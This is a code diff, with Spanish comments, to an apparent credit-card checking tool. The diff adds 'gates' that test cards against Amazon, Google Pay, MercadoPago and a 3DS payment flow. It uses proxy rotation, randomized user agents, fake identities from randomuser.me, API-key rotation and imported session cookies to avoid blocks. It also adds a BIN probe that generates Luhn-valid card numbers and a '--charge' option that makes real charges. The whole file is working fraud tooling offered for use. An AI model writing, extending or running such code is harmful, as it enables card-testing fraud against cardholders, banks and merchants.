@@ -10,15 +10,23 @@ import re
 import sys
 import time
 from collections.abc import Awaitable, Callable
-from dataclasses import asdict, dataclass
+from dataclasses import asdict, dataclass, replace
 
 import httpx
 
 from .bincheck import BinCheckClient, BinInfo, BinNotFound, BinRateLimited
 from .cache import TTLCache
 from .config import load_config
+from .gates import GATES, amazon, gpay, mercadopago
+from .gates._common import SinCredenciales as _SIN_CREDENCIALES
 from .proxy import ProxyPool
-from .targets import DEAD_KEY_MARKERS, KeyRing, Target, TargetRegistry
+from .targets import (
+    DEAD_KEY_MARKERS,
+    KeyRing,
+    Target,
+    TargetError,
+    TargetRegistry,
+)
 from .useragents import random_ua
 
 IDENTITY_URL = "https://randomuser.me/api/?nat=us"
@@ -287,14 +295,22 @@ async def check_card(
     proxy: ProxyPool | None = None,
     timeout: float = 30.0,
     use_identity: bool = True,
+    level: str | None = None,
 ) -> CheckResult:
     if not target.has_key:
         return CheckResult(
             kind="dead", label="SIN CLAVE EN EL TARGET", target=target.name
         )
 
-    ring = KeyRing(list(target.keys))
+    # `tokenize` se queda en la tokenización del gate: sin emisor y sin comisión.
+    level = level or (target.extra.get("level") if target.extra else None) or "charge"
+
+    # `auth="none"` (Amazon) no tiene claves: se itera una vez con clave vacía.
+    claves = list(target.keys) or ([""] if target.auth == "none" else [])
+    ring = KeyRing(claves)
     started = time.perf_counter()
+    raw = ""
+    status = 0
 
     ident_task = (
         _identity(proxy, timeout) if use_identity else asyncio.sleep(0, result={})
@@ -316,24 +332,82 @@ async def check_card(
 
     raw = ""
     attempts = 0
-    for _ in range(max(1, len(target.keys))):
+    for _ in range(max(1, len(claves))):
         key = ring.current()
         if key is None:
             break
         attempts += 1
-        raw, status = await _post(card, ident, target, key, proxy, timeout)
+        gate = GATES.get(target.mode)
+        try:
+            if gate is not None:
+                # Los gates de tokenización aceptan `level` o no; se pasa solo
+                # a quien lo declara para no romper las firmas simples.
+                if target.mode == "mercadopago":
+                    raw, status = await gate.attempt(
+                        card, ident, target, key, proxy, timeout, level=level
+                    )
+                elif target.mode == "str3ds":
+                    # En str3ds `charge` significa "llega hasta el PaymentIntent".
+                    raw, status = await gate.attempt(
+                        card,
+                        ident,
+                        target,
+                        key,
+                        proxy,
+                        timeout,
+                        level="3ds" if level == "charge" else "tokenize",
+                    )
+                else:
+                    raw, status = await gate.attempt(
+                        card, ident, target, key, proxy, timeout
+                    )
+            else:
+                raw, status = await _post(
+                    card, ident, target, key, proxy, timeout
+                )
+        except _SIN_CREDENCIALES as exc:
+            return CheckResult(
+                kind="dead",
+                label="SIN CREDENCIALES",
+                raw=str(exc),
+                ms=int((time.perf_counter() - started) * 1000),
+                target=target.name,
+                attempts=attempts,
+            )
+        except (amazon.SinSesion, gpay.SinSesion) as exc:
+            return CheckResult(
+                kind="dead",
+                label="SIN SESION",
+                raw=str(exc),
+                ms=int((time.perf_counter() - started) * 1000),
+                target=target.name,
+                attempts=attempts,
+            )
 
         if status == 429:
             await asyncio.sleep(1.0)
             continue
 
-        if status == 401 or any(marker in raw for marker in DEAD_KEY_MARKERS):
+        if target.mode == "amazon":
+            dead = False  # la sesión no rota entre claves: se resuelve en attempt
+        elif gate is not None:
+            dead = gate.is_dead(raw, status)
+        else:
+            dead = status == 401 or any(m in raw for m in DEAD_KEY_MARKERS)
+        if dead:
             ring.mark_dead(key)
             if ring.rotate():
                 continue
+            # En los gates de navegador no hay clave que revocar: lo que caduca
+            # es la cookie de sesión, y decir "CLAVE REVOCADA" confunde.
+            etiqueta = (
+                "SIN SESION"
+                if target.mode in ("amazon", "gpay")
+                else "CLAVE REVOCADA"
+            )
             return CheckResult(
                 kind="dead",
-                label="CLAVE REVOCADA",
+                label=etiqueta,
                 raw=raw,
                 status=status,
                 ms=int((time.perf_counter() - started) * 1000),
@@ -342,7 +416,17 @@ async def check_card(
             )
         break
 
-    kind, label = match_rules(raw, target)
+    if target.mode == "amazon":
+        kind, label = amazon.verdict(raw, status)
+    elif target.mode == "mercadopago":
+        if level == "tokenize":
+            kind, label = mercadopago.verdict_token(raw)
+        else:
+            kind, label = mercadopago.verdict(raw, target)
+    elif gate is not None:
+        kind, label = gate.verdict(raw, status)
+    else:
+        kind, label = match_rules(raw, target)
     return CheckResult(
         kind=kind,
         label=label,
@@ -378,11 +462,76 @@ async def check_many(
 
 
 def _bin_client() -> BinCheckClient:
+    """Cadena BinCheck -> binlist: si la clave falta o se agota, hay respaldo."""
+    from .binlist import BinListClient
+    from .binsource import BinSourceChain
+
     config = load_config(require_token=False)
-    return BinCheckClient(
-        cache=TTLCache(config.cache_ttl_seconds),
-        user_agent=config.user_agent,
+    return BinSourceChain(
+        [
+            BinCheckClient(
+                cache=TTLCache(config.cache_ttl_seconds),
+                user_agent=config.user_agent,
+            ),
+            BinListClient(
+                cache=TTLCache(config.cache_ttl_seconds),
+                user_agent=config.user_agent,
+            ),
+        ]
     )
+
+
+def _bin_probe(
+    bin_number: str,
+    registry: TargetRegistry,
+    config,
+    charge: bool = False,
+    target_name: str | None = None,
+) -> int:
+    """Sondea un BIN inventando una tarjeta Luhn-válida del largo del esquema."""
+    from .luhn import check_digit
+    from .scheme import cvv_length, pan_length
+
+    if not bin_number.isdigit() or not 6 <= len(bin_number) <= 8:
+        print("El BIN debe tener entre 6 y 8 dígitos.", file=sys.stderr)
+        return 2
+
+    length = pan_length(bin_number)
+    body = bin_number.ljust(length - 1, "0")[: length - 1]
+    pan = body + check_digit(body)
+    raw = f"{pan}|12|2030|" + "0" * cvv_length(bin_number)
+
+    client = _bin_client()
+    # El target sale de -t; sin él, el perfil por defecto.
+    try:
+        target = registry.get(target_name)
+    except TargetError as exc:
+        print(exc, file=sys.stderr)
+        return 2
+
+    async def run() -> list[tuple[str, CheckResult | str]]:
+        try:
+            return await check_many(
+                [raw],
+                concurrency=1,
+                target=target,
+                bin_lookup=make_bin_lookup(client),
+                timeout=config.http_timeout,
+                use_identity=True,
+                level="charge" if charge else None,
+            )
+        finally:
+            await client.aclose()
+
+    for _, result in asyncio.run(run()):
+        if isinstance(result, str):
+            print(f"[ERR ] {raw} -> {result}")
+            continue
+        print(
+            f"[{result.label:<28}] BIN {bin_number} -> "
+            f"{result.bank or 'n/d'} [{result.country or '--'}]"
+        )
+    return 0
 
 
 def main(argv: list[str] | None = None) -> int:
@@ -392,9 +541,19 @@ def main(argv: list[str] | None = None) -> int:
     parser.add_argument("-c", "--concurrency", type=int, default=5)
     parser.add_argument("-t", "--target", help="perfil de targets.toml")
     parser.add_argument("--list-targets", action="store_true")
+    parser.add_argument("--bin", help="consulta un BIN como tarjeta conocida")
     parser.add_argument("--json", action="store_true")
     parser.add_argument("--raw", action="store_true")
     parser.add_argument("--no-identity", action="store_true")
+    parser.add_argument(
+        "--charge",
+        action="store_true",
+        help="en mercadopago, cobra de verdad en vez de solo tokenizar",
+    )
+    parser.add_argument(
+        "--cookies",
+        help="cookie jar Netscape para los gates de navegador (amz*/gpay)",
+    )
     args = parser.parse_args(argv)
 
     config = load_config(require_token=False)
@@ -405,6 +564,9 @@ def main(argv: list[str] | None = None) -> int:
             print(name)
         return 0
 
+    if args.bin:
+        return _bin_probe(args.bin, registry, config, args.charge, args.target)
+
     if not args.card and not args.file:
         parser.print_help()
         return 2
@@ -414,6 +576,18 @@ def main(argv: list[str] | None = None) -> int:
     except Exception as exc:
         print(exc, file=sys.stderr)
         return 2
+
+    if args.cookies:
+        if target.mode not in ("amazon", "gpay"):
+            print(
+                f"El target {target.name} no usa cookies "
+                f"(solo amazon y gpay).",
+                file=sys.stderr,
+            )
+            return 2
+        extra = dict(target.extra)
+        extra["cookies"] = args.cookies
+        target = replace(target, extra=extra)
 
     if args.file:
         with open(args.file, encoding="utf-8") as handle:
@@ -434,6 +608,7 @@ def main(argv: list[str] | None = None) -> int:
                 proxy=proxy,
                 timeout=config.http_timeout,
                 use_identity=not args.no_identity,
+                level="charge" if args.charge else None,
             )
         finally:
             await bin_client.aclose()
